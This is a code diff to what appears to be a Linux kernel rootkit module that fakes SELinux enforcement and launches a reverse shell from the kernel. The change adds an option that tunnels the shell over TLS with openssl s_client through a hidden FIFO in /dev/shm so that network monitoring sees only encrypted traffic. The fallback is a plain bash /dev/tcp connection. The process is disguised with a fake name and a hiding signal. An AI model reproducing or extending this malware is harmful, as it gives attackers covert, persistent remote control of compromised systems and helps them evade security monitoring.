@@ -25,6 +25,12 @@ static void *selinux_state_ptr = NULL;
 static bool enforce_hook_active = false;
 static int fake_enforce_value = 1;
 
+/* Run the shell over TLS (openssl s_client) so on-path relays/observers see
+ * only TLS: insmod ... shell_tls=1 (default).  0 = plain /dev/tcp.
+ * If the openssl binary is missing the command falls back to plain /dev/tcp. */
+static bool shell_tls = true;
+module_param(shell_tls, bool, 0444);
+
 notrace static asmlinkage ssize_t hook_sel_write_enforce(
     struct file *filp,
     const char __user *buf,
@@ -124,13 +130,29 @@ notrace static void spawn_revshell(struct work_struct *work)
         u16 port = dyn_port();
 
         dyn_target(host, sizeof(host));
-        snprintf(cmd, sizeof(cmd),
-                 "bash -c '"
-                 "PID=$$; "
-                 "kill -59 $PID 2>/dev/null; "
-                 "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%u 0>&1"
-                 "' 2>/dev/null &",
-                 PROC_NAME, host, port);
+        if (shell_tls) {
+            snprintf(cmd, sizeof(cmd),
+                     "bash -c '"
+                     "PID=$$; kill -59 $PID 2>/dev/null; F=/dev/shm/.x$PID; "
+                     "if command -v openssl >/dev/null 2>&1; then "
+                     "rm -f $F; mkfifo -m 600 $F || exit 1; "
+                     "( sleep 1; rm -f $F ) >/dev/null 2>&1 & "
+                     "cat $F | ( exec -a \"%s\" /bin/bash ) 2>&1 | "
+                     "openssl s_client -quiet -connect %s:%u > $F 2>/dev/null; "
+                     "else "
+                     "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%u 0>&1; "
+                     "fi"
+                     "' 2>/dev/null &",
+                     PROC_NAME, host, port, PROC_NAME, host, port);
+        } else {
+            snprintf(cmd, sizeof(cmd),
+                     "bash -c '"
+                     "PID=$$; "
+                     "kill -59 $PID 2>/dev/null; "
+                     "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%u 0>&1"
+                     "' 2>/dev/null &",
+                     PROC_NAME, host, port);
+        }
     }
     
     sub_info = call_usermodehelper_setup(argv[0], argv, envp,
